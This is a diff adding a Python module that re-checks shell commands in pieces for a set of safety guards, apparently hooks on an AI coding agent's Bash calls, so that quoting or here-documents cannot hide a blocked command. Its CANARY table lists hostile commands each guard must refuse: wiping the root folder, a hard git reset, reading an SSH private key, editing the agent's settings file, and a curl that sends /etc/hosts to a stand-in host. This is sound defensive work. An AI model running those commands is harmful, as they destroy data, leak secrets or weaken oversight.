@@ -1,0 +1,556 @@
+"""extras.py: judge a command as a guard always has, and then once more in pieces.
+
+A guard's launcher runs this file with the guard's own Python on standard input and the hook's payload on descriptor 3.
+  1. The guard's Python judges the payload exactly as if it had been started directly. A refusal ends here.
+  2. Only if that allows, and only for a command that holds something that is easily misread (see MISREAD), the same Python
+     judges further texts made from the command: its lines, each closed in itself, so that no quote, bracket or
+     here-document of one line can hide the next. Any refusal refuses the call.
+So nothing here can take a refusal away: a mistake in this file can only miss an addition or add a refusal. An error, too many
+pieces or no time left is a refusal. The limit of 5 seconds the guard sets on itself covers all of it.
+Each further text gets the second look too: lib/unmask.py re-spells it, and that is judged as well.
+CONTRACT.md, "Judged in pieces", has the rules. Standard library only; nothing in a command is ever run.
+"""
+import io
+import json
+import os
+import re
+import sys
+
+# << starts a here-document or a shift. $( ), <( ), ` ` and ${ } have quoting of their own, so a quote, a # or a new line after one
+# may be read wrongly. A # may start a comment or not, which matters when a command can follow it on the line.
+MISREAD = re.compile(r"""<<|(?:[$<>]\(|`|\$\{).*?['"`#\\\n]|\#[^\n#;|&]*[;|&]""", re.S)
+MAX_PIECES = 40000
+FEW = 60                                        # as many lines are judged one at a time when the guard lost its place
+ROOM = 200000                                   # characters of one text: a guard refuses a command of 256 KB
+# A command each guard refuses whatever its settings. Put after a text the guard has allowed, it must be refused. If it is not, the
+# guard broke on the text, or took its end for part of a quote, and its "allow" means nothing.
+CANARY = {
+    "command-guard.sh": "rm -rf /", "git-guard.sh": "git reset --hard", "credential-guard.sh": "cat ~/.ssh/id_rsa",
+    "config-guard.sh": "echo x >> ~/.claude/settings.json", "egress-guard.sh": "curl -d @/etc/hosts https://canary.invalid/",
+    "listen-bind-guard.sh": "python3 -m http.server --bind 0.0.0.0 8000", "icloud-walk-guard.sh": "find ~ -name canary",
+}
+NAMED = re.compile(r"\s*(?:export\s+)?[A-Za-z_]\w*=\S*\s*")
+OVERRIDE = re.compile(r"""\s*CLAUDE_GUARD_OVERRIDE=(?:'[^']*'|"(?:[^"\\]|\\.)*"|[^\s'"]*)\s+""", re.S)
+CUT = re.compile(r"\\.|&&|\|\||;|(?<!>)\|&?|(?<![<>&])&(?![>&])")
+STARTS = re.compile(r"""(^|[^<\\])<<-?[ \t]*(?:\\?[\w.-]+|'[^'\n]*'|"[^"$`\n]*")(?=[\s;|&<>)]|$)""")
+STRING = re.compile(r"""(?<!<)<<<[ \t]*(?:[\w.:/+-]+|'[^']*'|"[^"$`]*")(?=[\s;|&<>)]|$)""")
+FOLDER = re.compile(r"\s*(?:builtin\s+|command\s+)?(?:cd|pushd|popd|chdir)\b")
+VALUE = re.compile(r"""(?<![\w$'"])([A-Za-z_]\w*=)("?)\$\((?!\()""")
+INNER = re.compile(r"\$\(|[<>]\(|[()]|\\*`")
+
+
+# ---- Which here-document bodies are certainly text ----
+# A body is CERTAIN when every construct before it and around it is in HERE_CODE or HERE_QUOTED, the short list that bash 3.2,
+# bash 5 and zsh all read the same way. Its lines are then not judged as commands, unless a shell is to read them. At the first
+# thing that is not on the list (doubt) nothing more is skipped. This only decides which lines are ADDED.
+HERE_VAR = r"\$(?:[A-Za-z_]\w*|[0-9@*?$!#-](?![\w{\[(])|\{[!#]?\w+(?:\[[\w@*]+\])?(?:(?::?[-=+?]|[:%#/^,])[\w./:@*,^%#+=-]*)?\})"
+HERE_SUM = r"\$\(\([\w +*/%<>-]*\)\)"
+# Forms with nothing in them that could open or close anything: ((n=2)), `date +%F`, ${x// /_}
+HERE_PLAIN = r"\(\([\w +*/=%:.-]*\)\)|`[\w +*/=%:.-]*`|\$\{\w+[\w +*/=%:.-]*\}"
+HERE_CODE = re.compile(r"""(?P<blank>[ \t]+)|(?P<newline>\n)|(?P<joined>\\\n)|(?P<word>\\[!-~]|'[^']*'|\$'(?:[^'\\]|\\[^'])*'|"""
+                       + HERE_VAR + "|" + HERE_SUM + "|" + HERE_PLAIN + r"""|[^\s\\'"$`#;|&()<>]+)|(?P<space>\\[ ])|(?P<open>")|(?P<sub>\$\((?!\())"""
+                       r"""|(?P<comment>\#)|(?P<text><<<(?!<))|(?P<here><<(?P<dash>-?)[ \t]*(?:(?P<quote>['"])(?P<in>\w[\w.-]*)(?P=quote)"""
+                       r"""|(?P<bare>(?!\d+[<>])\w[\w.-]*))(?=[ \t\n;|&>]))|(?P<operator>[;|&]|(?<![<>])(?<![\s;|&]=)\((?!\()|\)|<(?![<(])|>(?!\())""", re.A)
+HERE_QUOTED = re.compile(r"""(?P<word>[^"\\$`]+|\\(?:.|\n)|""" + HERE_VAR + "|" + HERE_SUM + "|" + HERE_PLAIN.partition("|")[2] + r"""|\$(?=["\s]))|(?P<close>")|(?P<sub>\$\((?!\())""", re.A)
+HERE_RUNS = re.compile(r"\\|`|\$\(")
+HERE_CLOSERS = re.compile(r"\$\(|[\\'\"()]|(?<=[\s;|&(])#")
+HERE_SHELLS = re.compile(r"(?:ba|z|k|da|a|fi|c|tc|mk)?sh")
+
+
+def here_close(text, i, comments=False):
+    """The index after the ) that closes a $( whose text starts at i, found by quotes and parentheses alone (and, if asked,
+    comments); None when there is none. A $( inside "..." has quotes of its own."""
+    depth, double, outer = 1, False, []
+    while True:
+        m = HERE_CLOSERS.search(text, i)
+        if not m:
+            return None
+        c, i = m.group(0), m.end()
+        if c == "\\":
+            i += 1
+        elif c == '"':
+            double = not double
+        elif c == "'" and not double:
+            i = text.find("'", i) + 1
+            if not i:
+                return None
+        elif c == "#":
+            if comments and not double:
+                i = text.find("\n", i) + 1 or len(text)
+        elif c == "$(" and double:
+            outer.append(depth)
+            depth, double = 1, False
+        elif c != ")" and not double:
+            depth += 1
+        elif not double:
+            depth -= 1
+            if not depth and not outer:
+                return i
+            if not depth:
+                depth, double = outer.pop(), True
+
+
+def here_agree(text, start, end, quoted):
+    """Whether bash 3.2 runs nothing else in text[start:end], the inside of a $( ) that holds a here-document. It finds the
+    end by quotes, parentheses and comments, so it may take a ) in the body for it. Inside "..." the rest is then quoted
+    text, up to a quote. Both ways of reading a # must come out right."""
+    return all(here_agrees(text, end, quoted, here_close(text, start, way)) for way in (False, True))
+
+
+def here_agrees(text, end, quoted, i):
+    if i is None or i == end:
+        return True                         # it finds no end: an error, and nothing runs
+    if i > end or not quoted:
+        return False
+    inside = True
+    for c in text[i:end]:
+        if c == '"':
+            inside = not inside
+        elif c in "\\`$" or (not inside and not (c.isalnum() or c in " .,:-_/")):
+            return False
+    return inside
+
+
+def here_tick(text, i):
+    """(the command in the `...` whose text starts at i, the index after it)."""
+    j = i
+    while j < len(text) and text[j] != "`":
+        j += 2 if text[j] == "\\" else 1
+    return re.sub(r"\\([`$\\])", r"\1", text[i:j]), min(j + 1, len(text))
+
+
+def here_runs(body):
+    """The commands in $(...) and `...` in a body whose end word is not quoted: the shell runs them to fill it in."""
+    found, i, line, tries = [], 0, -1, 0
+    while True:
+        m = HERE_RUNS.search(body, i)
+        if not m:
+            return list(dict.fromkeys(found))
+        i = m.end()
+        if m.group(0) == "\\":
+            i += 1
+        elif m.group(0) == "`":
+            run, i = here_tick(body, i)
+            found.append(run)
+        elif not body.startswith("(", i):   # $(( 1 + $(cmd) )): go on inside it
+            tries += 1
+            j = here_close(body, i) if tries < 40 else None
+            if j and not re.search(r"\bcase\b|#|<<", body[i:j]):
+                found.append(body[i:j - 1])
+                i = j
+            elif i > line:                  # its end is not certain: the rest of its line, and once the rest of the body
+                rest = [body[i:]] if line < 0 else []
+                line = body.find("\n", i) % (len(body) + 1)
+                end = here_close(body[i:line], 0)
+                found += [body[i:i + end - 1] if end else body[i:line]] + rest
+
+
+def here_documents(text, quotes=None):
+    """([document, ...], places where a comment starts, where doubt starts or None). A document is (where its << is, where
+    its end word stops, whether that is quoted, body start, body end, start of the line after it, whether it is in
+    a $( )). `quotes` collects (start, end) of each quoted word in which nothing is run."""
+    docs, comments, waiting, i, n, before, brackets, clear = [], set(), [], 0, len(text), "newline", 0, 0
+    stack = []                              # what is open: ('"', start) or ("$(", start of its text, in quotes, documents so far)
+    while i < n:
+        quoted = bool(stack) and stack[-1][0] == '"'
+        m = (HERE_QUOTED if quoted else HERE_CODE).match(text, i)
+        if not m:
+            break
+        kind, at, i = m.lastgroup, i, m.end()
+        if waiting and kind not in ("newline", "joined") and (kind == "sub" or "\n" in m.group(0)):
+            i = at                          # a << and its body with something open between them
+            break
+        if kind == "joined" and stack:
+            i = at                          # "ca\\<newline>se" is the word case
+            break
+        if quoted:
+            if kind == "close":
+                start = stack.pop()[1]
+                if quotes is not None and not re.search(r"`|\$\(", text[start:i]):
+                    quotes.append((start, i))
+                before = "word"
+            elif kind == "sub":
+                stack.append(("$(", i, True, len(docs), at))
+                before = "newline"
+            continue
+        if kind == "open":
+            stack.append(('"', at, False, len(docs), at))
+        elif kind == "sub":
+            stack.append(("$(", i, False, len(docs), at))
+            before = "newline"
+            continue
+        elif kind == "comment":
+            end = text.find("\n", at) % (n + 1)
+            if not stack and before == "newline":
+                comments.add(at)            # the first thing on its line, with nothing open
+                i = end
+                continue
+            if at >= clear and re.search(r"""['"`$\\(){}\[\]]|<<""", text[at:end]):
+                break                       # it may or may not be a comment, and what follows could then be read two ways
+            kind, clear = "word", end           # the rest of the line has been looked at
+        elif kind == "here":
+            if before not in ("blank", "newline", "operator") or brackets or text[at - 1:at] == "(":
+                i = at
+                break
+            waiting.append((at, i, m.group("in") or m.group("bare"), bool(m.group("in")), bool(m.group("dash"))))
+            kind = "word"
+        elif kind == "newline":
+            done = []
+            for start, stop, word, bare, dash in waiting:
+                body = i
+                while i < n:
+                    e = text.find("\n", i)
+                    e = n if e < 0 else e
+                    line = text[i:e].lstrip("\t") if dash else text[i:e]
+                    if line == word:
+                        done.append((start, stop, bare, body, i, min(e + 1, n), bool(stack)))
+                        i = min(e + 1, n)
+                        break
+                    if not bare and line.endswith("\\"):
+                        after = text[e + 1:text.find("\n", e + 1) % (n + 1)]          # joined to this line: is that the end word?
+                        after = after.lstrip("\t") if dash else after
+                        if word in (after, line[:-1] + after):
+                            break
+                    if stack and line.startswith(word) and ")" in line:
+                        break               # a joined line, or EOF): the end is not certain
+                    i = e + 1
+            if len(done) < len(waiting):
+                i = waiting[0][0]           # one of them has no certain end
+                break
+            docs += done
+            waiting = []
+        elif kind == "operator":
+            c = m.group(0)
+            if stack and c == "(" or waiting and c in "()":
+                i = at
+                break
+            if stack and c == ")":
+                _, start, inner, had, _ = stack.pop()
+                if len(docs) > had and not here_agree(text, start, i, inner):
+                    stack.append(("$(", start, inner, had, start))
+                    break
+        elif kind == "word":
+            word = m.group(0)
+            if quotes is not None and word[0] == "'":
+                quotes.append((at, i))
+            kind = "word" if word[0] != "$" else "other"
+            if stack and re.search(r"\bcase\b", word):
+                i = at
+                break
+            if word[0] not in "\\'$":
+                for c in re.findall(r"[\[\]]", word):
+                    brackets = max(0, brackets + (1 if c == "[" else -1))
+        if kind != "blank" or before != "newline":
+            before = kind if kind != "operator" or m.group(0) in ";|&" else "other"
+    if i >= n and not stack and not waiting:
+        return docs, comments, None
+    if stack:                               # what is in a $( ) or a quote that never closed as expected is not certain either
+        docs, i = docs[:stack[0][3]], min(i, stack[0][4])
+    return docs, comments, min([i] + [w[0] for w in waiting])
+
+
+# ---- The further texts ----
+def closed(row):
+    """(the line with the quote it leaves open closed, whether its quotes and brackets were closed already)."""
+    quote, k, depth, ticks = "", 0, 0, 0
+    while k < len(row):
+        c = row[k]
+        if c == "\\" and quote != "'":
+            k += 1
+        elif quote:
+            quote = "" if c == quote else quote
+        elif c in "'\"":
+            quote = c
+        elif c in "()":
+            depth += 1 if c == "(" else -1
+            if depth < 0:
+                break
+        elif c == "`":
+            ticks += 1
+        k += 1
+    good = not quote and not depth and not ticks % 2 and k <= len(row)
+    if depth < 0:
+        return closed(row.replace("(", " ").replace(")", " "))[0], False
+    return row + ("\\" if k > len(row) else "") + quote, good
+
+
+def bits(part):
+    """A part cut at every bracket and backtick, each (text, whether it follows one). A NAME= whose value goes on
+    after the cut says nothing true about it: left out."""
+    found = INNER.split(part)
+    return [(closed(bit)[0], k > 0) for k, bit in enumerate(found)
+            if bit.strip() and not (k < len(found) - 1 and re.fullmatch(r"\s*(?:export\s+|local\s+|readonly\s+)?\w+=\S*", bit))]
+
+
+def values(row):
+    """The assignments on one line whose value is a substitution with a separator in it, whole: T=$(cd "$(mktemp -d)" && pwd)."""
+    for m in VALUE.finditer(row):
+        end = here_close(row, m.end())
+        if not end:
+            return                              # nor does a later one in it close: looking on would take time for nothing
+        if CUT.search(row, m.end(), end):
+            yield m.group(1) + row[m.end(1):end] + ('"' if m.group(2) else "")
+
+
+def pieces(row, depth):
+    """The commands on one line, each (text, whether it is inside brackets), cut at ; & and | whatever is quoted. A part is cut at its
+    brackets and backticks as well when they do not pair up, quoted or not, or when a # or a \\` stands beside them: some reading may
+    take the next line for a part of it. `depth` is how many brackets the lines before leave open."""
+    runs = [(closed(run)[0], True) for run in here_runs(row)] if "<<<" in row else []
+    row, k = re.sub("<<<", "< < <", STRING.sub(" ", row)), 0
+    out = runs + [(value, depth > 0) for value in values(row)]
+    for m in list(CUT.finditer(row)) + [None]:
+        if m and m.group(0)[0] == "\\":         # \; is a plain character
+            continue
+        inside = depth > 0 or ticks(row[:k])
+        part, k = row[k:m.start() if m else len(row)], m.end() if m else 0
+        out += [(closed(run)[0], True) for run in here_runs(part)]     # some guards do not look inside "$( )"
+        paired = part.count("(") == part.count(")") and not ticks(part) and not ("#" in part and INNER.search(part)) and "\\`" not in part
+        if paired and closed(part)[1]:
+            out.append((part, inside))
+        else:
+            out += [(bit, inside or after) for bit, after in bits(part)]
+        depth = max(0, depth + part.count("(") - part.count(")"))
+    return [(text, inside) for text, inside in out if text.strip()]
+
+
+def ticks(text):
+    return text.count("`") % 2 == 1
+
+
+def scoped(items):
+    """A cd inside brackets ends with them. So it is left out of the common text, where it would move every later command to
+    another folder, and what stands inside the same brackets is a text of its own."""
+    common, own, run = [x for x, inside in items if not (inside and FOLDER.match(x))], [], []
+    names = [x for x in common if NAMED.fullmatch(x)]
+    for x, inside in items + [("", False)]:
+        if inside:
+            run.append(x)
+        else:
+            if any(FOLDER.match(y) for y in run):
+                own.append(names + run)
+            run = []
+    return [common] + own
+
+
+def further(command):
+    """The further texts to judge, each (what goes first, its lines, whether they are whole lines and not pieces): [] for most."""
+    if not MISREAD.search(command):
+        return []
+    m = OVERRIDE.match(command)
+    first = m.group(0) if m else ":\n"         # an override counts only where it is: before the whole command
+    text = command[m.end():] if m else command
+    quotes = []
+    docs, comments, doubt = here_documents(text, quotes)
+    # What is left out or rewritten: (start, end, what stands there in the lines, what stands there in the pieces).
+    edits, runs = [], []
+    for at in comments:
+        edits.append((at, text.find("\n", at) % (len(text) + 1), "", ""))
+    for _, _, quoted, start, end, after, nested in docs:
+        words = re.split(r"[\s|;&()]+", text[text.rfind("\n", 0, start - 1) + 1:start])
+        if not any(HERE_SHELLS.fullmatch(os.path.basename(w)) for w in words):      # else a shell reads it: its lines are commands
+            edits.append((start, after, "", ""))
+            runs += [] if quoted else here_runs(text[start:end])
+    for start, end in quotes:                   # a quoted word over several lines, or with a separator in it, is one word
+        if (doubt is None or end <= doubt) and re.search(r"[\n;|&`()#]", text[start:end]):
+            edits.append((start, end, text[start:end].replace("\n", " "), text[start] + "_" + text[start]))
+    lines, cut, k = [], [], 0
+    for start, end, row, piece in sorted(edits):
+        if start >= k:
+            lines += [text[k:start], row]
+            cut += [text[k:start], piece]
+            k = end
+    lines, cut = ("\n".join(["".join(x) + text[k:]] + runs).replace("\r\n", "\n") for x in (lines, cut))
+    lines, cut = (x.replace("\\''", "\"'\"'") for x in (lines, cut))      # the same quote, in the form every guard follows
+    found = []
+    for joined in ("", None):                   # a line that ends in a backslash: with the next one, and by itself
+        for source, whole in ((lines, True), (cut, False)):
+            one = source.replace("\\\n", "") if joined is not None else source
+            # The bodies are dealt with, so no line may start a here-document again: its << and end word go.
+            rows = [re.sub(r"(?<!<)<<(?!<)", "< <", STARTS.sub(r"\1 ", r)) for r in one.split("\n") if r.strip()]
+            items, depth = [], 0
+            for r in rows:
+                items += ([(r, depth > 0)] if closed(r)[1] else []) if whole else pieces(r, depth)
+                depth = max(0, depth + r.count("(") - r.count(")"))
+            if len(items) > MAX_PIECES:
+                raise ValueError("more than %d pieces" % MAX_PIECES)
+            for part in scoped(items):
+                if part and part not in [x[1] for x in found]:
+                    found.append((first, part, whole))
+    return found
+
+
+def texts(first, lines):
+    """The lines as one text, or as a few when there are too many for one, each with the plain NAME=value lines before it."""
+    if sum(map(len, lines)) + len(lines) < ROOM:
+        return [first + "\n".join(lines)]
+    names = [x for x in lines if NAMED.fullmatch(x)]
+    out, size = [[]], 0
+    for x in lines:
+        if size > ROOM // 2:
+            out, size = out + [names[:]], sum(map(len, names))
+        out[-1].append(x)
+        size += len(x) + 1
+    return [first + "\n".join(x) for x in out]
+
+
+# ---- Running the guard's own code ----
+class Held(io.TextIOBase):
+    """Standard error while a further text is judged: a refusal of it is passed on, and nothing about the canary."""
+
+    def __init__(self, real):
+        self.real, self.text, self.quiet = real, "", False
+
+    def write(self, s):
+        self.text += s
+        return len(s)
+
+    def flush(self):
+        if "BLOCKED" in self.text and not self.quiet:
+            self.real.write(self.text)
+            self.real.flush()
+            self.text = ""
+
+
+class Judge(object):
+    """The guard's own code, run on one command after another in this process."""
+
+    def __init__(self, code, raw, name):
+        self.code, self.raw, self.name, self.data, self.spelled = code, raw, name, None, None
+
+    def run(self, raw):
+        """Its exit code for one payload. An exception it lets out goes on to the caller."""
+        import tempfile
+        with tempfile.TemporaryFile() as fh:
+            fh.write(raw)
+            fh.seek(0)
+            spare = os.dup(fh.fileno())         # the file may have been given number 3 itself
+        if spare != 3:
+            os.dup2(spare, 3)
+            os.close(spare)
+        try:
+            exec(self.code, {"__name__": "__main__", "__builtins__": __builtins__})
+        except SystemExit as e:
+            return e.code if isinstance(e.code, int) else 0 if e.code is None else 1
+        return 0
+
+    def ask(self, command):
+        return self.run(json.dumps(dict(self.data, tool_input=dict(self.data["tool_input"], command=command))).encode())
+
+    def refused(self, command):
+        """Judge one text. A refusal ends the call."""
+        rc = self.ask(command)
+        if rc:
+            sys.stderr.flush()
+            if rc != 2:
+                raise ValueError("the check ended with code %d" % rc)
+            os._exit(2)
+
+    def sees(self, command):
+        """Whether the guard still refuses its canary after this text."""
+        if not self.canary:
+            return True
+        m = OVERRIDE.match(command)                                     # an override must not cover it
+        sys.stderr.quiet = True
+        rc = self.ask((":\n" + command[m.end():] if m else command) + "\n" + self.canary)
+        sys.stderr.quiet, sys.stderr.text = False, ""
+        return rc == 2
+
+    def plain(self, text):
+        """What the second look makes of a text, by itself: "" when it is as plain as it can be."""
+        if self.spelled is None:
+            import importlib.util
+            spec = importlib.util.spec_from_file_location("unmask", os.path.join(os.path.dirname(os.path.abspath(__file__)), "unmask.py"))
+            self.spelled = importlib.util.module_from_spec(spec)
+            sys.dont_write_bytecode = True
+            spec.loader.exec_module(self.spelled)
+        plain, gave_up = self.spelled.plain_result(text)
+        if gave_up:
+            raise ValueError("its plain spelling could not be worked out")
+        return plain if plain and plain != text else ""
+
+    def followed(self, text):
+        """Judge one text and its plain spelling. Whether the guard followed both to the end."""
+        good = True
+        for one in (text, self.plain(text)):
+            if one:
+                self.refused(one)
+                good = self.sees(one) and good
+        return good
+
+    def lines(self, first, names, lines, whole):
+        """The guard lost its place somewhere in these lines: judge them in halves, down to the line where it does, each group after
+        the plain NAME=value lines. A whole line may be one the guard cannot follow to its end: its pieces are judged too. A piece it
+        cannot follow is cut at its brackets. If that does not help, the call is refused."""
+        if len(lines) > 1:
+            for half in (lines[:len(lines) // 2], lines[len(lines) // 2:]):
+                if not self.followed(first + "\n".join(names + half)):
+                    self.lines(first, names, half, whole)
+        elif not whole:
+            for bit, _ in bits(lines[0]):
+                if not self.followed(first + "\n".join(names + [bit])):
+                    raise ValueError("a line of it could not be read")
+
+    def pieces(self, command):
+        """The whole command has been allowed. Judge its further texts, each as it is and in its plain spelling."""
+        found = further(command)
+        if not found:
+            return
+        canary = CANARY.get(self.name, "")
+        self.canary = canary if canary and not self.off(canary) else ""
+        lost = not self.sees(command)
+        for first, lines, whole in found:
+            names = list(dict.fromkeys(x for x in lines if NAMED.fullmatch(x)))
+            for text in texts(first, lines):
+                if not self.followed(text):
+                    self.lines(first, names, lines, whole)
+                    break
+            if lost:                            # the old reading does not follow this command: smaller groups, so that no two
+                step = 1 if len(lines) <= FEW else max(FEW, len(lines) // 8 + 1)      # mistakes can cancel out unseen
+                for k in range(0, len(lines), step):
+                    group = lines[k:k + step]
+                    if not self.followed(first + "\n".join([n for n in names if n not in group] + group)):
+                        self.lines(first, names, group, whole)
+
+    def off(self, canary):
+        """Whether this guard allows its canary by itself: it is switched off, or has nothing to do on this machine."""
+        sys.stderr.quiet = True
+        rc = self.ask(canary)
+        sys.stderr.quiet, sys.stderr.text = False, ""
+        return rc != 2
+
+    def start(self):
+        rc = self.run(self.raw)                 # the guard forks here: what follows runs in the child it is timing
+        if rc:
+            sys.stdout.flush()
+            sys.exit(rc)
+        try:
+            self.data = json.loads(self.raw.decode("utf-8", "replace"))
+            command = (self.data.get("tool_input") or {}).get("command") if self.data.get("tool_name") in ("Bash", "Monitor") else None
+            if not isinstance(command, str) or not MISREAD.search(command):
+                return
+
+            def no_fork():
+                raise OSError("one child times all of it")
+            os.fork = no_fork
+            os.environ["CLAUDE_SAFETY_LOG_DIR"] = os.devnull + "/none"  # rows are written for the whole command only
+            sys.stdout.flush()
+            sys.stdout, sys.stderr = open(os.devnull, "w"), Held(sys.stderr)
+            self.pieces(command)
+        except BaseException as e:
+            sys.stderr = sys.__stderr__
+            sys.stderr.write("BLOCKED by %s [TOO_COMPLEX]: this command could not be judged in pieces (%s: %s), so it is refused rather "
+                             "than let through unchecked.\nDO THIS INSTEAD: split it into smaller commands (put long data in a file "
+                             "first and refer to the file), or ask the person to run it themselves.\n"
+                             % (self.name.replace(".sh", ""), type(e).__name__, str(e)[:80]))
+            sys.stderr.flush()
+            os._exit(2)
+        os._exit(0)
+
+
+if __name__ == "__main__":
+    with os.fdopen(3, "rb") as fh:
+        payload = fh.read()
+    Judge(compile(sys.stdin.buffer.read(), "guard", "exec"), payload, os.path.basename(sys.argv[1])).start()
+
+# guard-end
